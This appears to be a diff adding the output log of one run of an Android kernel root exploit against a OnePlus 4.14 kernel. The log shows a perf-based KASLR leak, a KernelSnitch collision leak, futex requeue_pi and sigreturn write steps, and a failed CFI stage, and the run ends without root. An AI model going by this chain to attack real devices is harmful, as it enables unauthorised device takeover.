@@ -1,0 +1,209 @@
+=== preload log opened pid=4507 ts=1796394046.904 ===
+[22:20:46.916] [+] preload starting pid=4507
+
+[22:20:46.934] uid_before=2000 gid=2000 euid=2000
+
+[22:20:46.937] [+] startup context pid=4507 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[22:20:46.939] [+] startup limits pid=4507 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[22:20:46.941] [+] build config pid=4507 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[22:20:46.942] [+] p0 profile pid=4507 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[22:20:47.042] [*] perf sample ip=ffffff957d582ed0
+
+[22:20:47.045] [*] perf sample ip=ffffff957d483cd4
+
+[22:20:47.047] [*] perf sample ip=ffffff957d58061c
+
+[22:20:47.048] [*] perf sample ip=ffffff957d483cd4
+
+[22:20:47.050] [*] perf sample ip=ffffff957d57e648
+
+[22:20:47.051] [*] perf sample ip=ffffff957d580620
+
+[22:20:47.052] [*] perf sample ip=ffffff957d483cd4
+
+[22:20:47.053] [*] perf sample ip=ffffff957d57e8f0
+
+[22:20:47.055] [*] perf kaslr head=32752 tail=0 samples=2047
+
+[22:20:47.056] [*] perf kaslr votes=572 slide=0000001575400000
+
+[22:20:47.057] [+] perf-kaslr-ok pid=4507 base=ffffff957d480000 slide=0000001575400000
+
+[22:20:49.242] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[22:20:50.843] [*] start finding collisisons
+
+[22:20:50.848] [*] target    0000007f4ee090e0
+
+[22:20:51.793] [*]   0000006c5e3efcb0
+
+[22:20:53.285] [*]   0000006c5e90f5b0
+
+[22:20:54.033] [*]   0000006c5e94b790
+
+[22:20:54.964] [*]   0000006c5ead63e8
+
+[22:20:57.830] [*]   0000006c5f8f44d8
+
+[22:20:57.834] [*] found 5 collisisons
+
+[22:21:00.579] [*] PERF_MM_MATCH=ffffffe381a06900
+
+[22:21:00.590] [*] KernelSnitch child mm=ffffffe381a06900
+
+[22:21:00.593] [*] prepare page base=ffffffe381a00000 anchor=ffffffe381a06000 leaked=ffffffe381a06900 mode=0
+
+[22:21:00.594] [*] payload selfcheck lock1=ffffffe381a06500 lock2=ffffffe381a06500 want=ffffffe381a06500
+
+[22:21:00.600] [*] prepare reclaim close memfd leak=1407
+
+[22:21:00.603] [*] prepare reclaim sends done
+
+[22:21:00.606] [*] done
+
+[22:21:01.923] [*] write oracle boot_id target=ffffff957faeaf68
+
+[22:21:01.927] [*] main route start page_base=ffffffe381a00000 fake_lock=ffffffe381a064d0 fake_w0=ffffffe381a06500 task=ffffffe381a06600 write_target=ffffff957faeaf68 write_value=ffffffe381a06800
+
+[22:21:01.932] [*] waiter-prio-pre tid=10044 prio=20
+
+[22:21:02.035] [*] requeue_pi ret=-1 errno=35 f_wait=0
+
+[22:21:09.932] [*] wait_requeue_pi ret=-1 errno=110
+
+[22:21:09.940] [*] sigreturn arm lock=ffffffe381a064d0 w0=ffffffe381a06500 task=ffffffe381a06600 fops=ffffffe381a06800 target=ffffff957faeaf68
+
+[22:21:09.950] [*] sigprobe ip=ffffff957d48a580 tid=43138651525531 abi=2 x27=ffffff801db3bec0 sp=ffffff801db3bbf0
+
+[22:21:09.953] [*] sigprobe ip=ffffff957d48b200 tid=43138651525531 abi=2 x27=0000007c5e313af0 sp=ffffff801db3bbf0
+
+[22:21:09.955] [*] sigprobe ip=ffffff957d48a380 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.956] [*] sigprobe ip=ffffff957d48a308 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.958] [*] sigprobe ip=ffffff957d48a2e0 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.959] [*] sigprobe ip=ffffff957d48a36c tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.961] [*] sigprobe ip=ffffff957d48a2b8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.963] [*] sigprobe ip=ffffff957d48a2d4 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.964] [*] sigprobe ip=ffffff957d48a308 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.966] [*] sigprobe ip=ffffff957d48a2cc tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.967] [*] sigprobe ip=ffffff957d48a2fc tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.969] [*] sigprobe ip=ffffff957d48a2a4 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.973] [*] sigprobe ip=ffffff957d48a280 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.974] [*] sigprobe ip=ffffff957d48a2f8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.976] [*] sigprobe ip=ffffff957d48ab00 tid=43138651525531 abi=2 x27=0000000000001000 sp=ffffff801db3bbf0
+
+[22:21:09.978] [*] sigprobe ip=ffffff957d48a310 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.979] [*] sigprobe ip=ffffff957d48a374 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.981] [*] sigprobe ip=ffffff957d48a2e0 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.982] [*] sigprobe ip=ffffff957d48a2c0 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.984] [*] sigprobe ip=ffffff957d48a380 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.986] [*] sigprobe ip=ffffff957d48a2b8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.987] [*] sigprobe ip=ffffff957d48a2ac tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.989] [*] sigprobe ip=ffffff957d48a2e0 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.991] [*] sigprobe ip=ffffff957d48a2c4 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.992] [*] sigprobe ip=ffffff957d48a390 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.994] [*] sigprobe ip=ffffff957d48a2e0 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.995] [*] sigprobe ip=ffffff957d48a2e4 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.997] [*] sigprobe ip=ffffff957d48a2e0 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:09.998] [*] sigprobe ip=ffffff957d48a2fc tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.000] [*] sigprobe ip=ffffff957d48a2cc tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.001] [*] sigprobe ip=ffffff957d48a380 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.003] [*] sigprobe ip=ffffff957d48a304 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.004] [*] sigprobe ip=ffffff957d48a380 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.006] [*] sigprobe ip=ffffff957d48a380 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.007] [*] sigprobe ip=ffffff957d48a308 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.009] [*] sigprobe ip=ffffff957d48a370 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.010] [*] sigprobe ip=ffffff957d48a308 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.012] [*] sigprobe ip=ffffff957d48a2ec tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.013] [*] sigprobe ip=ffffff957d48a36c tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.015] [*] sigprobe ip=ffffff957d48a2b8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.017] [*] sigprobe ip=ffffff957d48a304 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.019] [*] sigprobe ip=ffffff957d48a2b8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.020] [*] sigprobe ip=ffffff957d48a2f4 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.022] [*] sigprobe ip=ffffff957d48a36c tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.023] [*] sigprobe ip=ffffff957d48a2f4 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.025] [*] sigprobe ip=ffffff957d48a2e8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.027] [*] sigprobe ip=ffffff957d48a380 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.030] [*] sigprobe ip=ffffff957d48a29c tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.031] [*] sigprobe ip=ffffff957d48a2c4 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.033] [*] sigprobe ip=ffffff957d48a2f0 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.035] [*] sigprobe ip=ffffff957d48a36c tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.036] [*] sigprobe ip=ffffff957d48a2ac tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.038] [*] sigprobe ip=ffffff957d48a304 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.039] [*] sigprobe ip=ffffff957d48a2d8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.041] [*] sigprobe ip=ffffff957d48a2b8 tid=43138651525531 abi=2 x27=00000000fffffff2 sp=ffffff801db3bbf0
+
+[22:21:10.042] [*] sigreturn overlay base=ffffff801db3bc30 lock=ffffff801db3bc30 w0=ffffff801db3bc70 waiter=ffffff801db3bd30 value=ffffff801db3bdb0 target=ffffff957faeaf68
+
+[22:21:10.044] [*] sigreturn route done ctx_off=0 magic=46508001 size=210 calls=8 success=8 completed=8
+
+[22:21:10.046] [*] ghost disarm ret=-1 errno=110
+
+[22:21:10.051] [-] waiter-prio-post tid=10044 open errno=2
+
+[22:21:10.054] [*] sigroute done calls=8 success=8 cfi_done=0
+
+[22:21:10.056] [*] cfi step4 rb=0 pre=0000000000000000 fake=ffffffe381a06800 misc=ffffff957f9910a8
+
+[22:21:10.057] [-] sigroute cfi failed step=4 errno=0
+
+[22:21:10.059] [+] pipe-physrw-summary pid=4507 done=0 root=0 kaslr=1 base=ffffff957d480000 slide=0000001575400000
+
+[22:21:10.060] [+] pipe physrw pid=4507 done=0 root=0 kaslr=1 read_ok=0 write_ok=0 rw64=0/0 uid=4294967295->4294967295 sid=4294967295/4294967295->4294967295/4294967295 selinux=255->255 setgid=-1 setuid=-1 setenforce=-1/0
+
+[22:21:15.062] exploit finished rc=0 uid_after=2000 euid_after=2000 root=NO
+
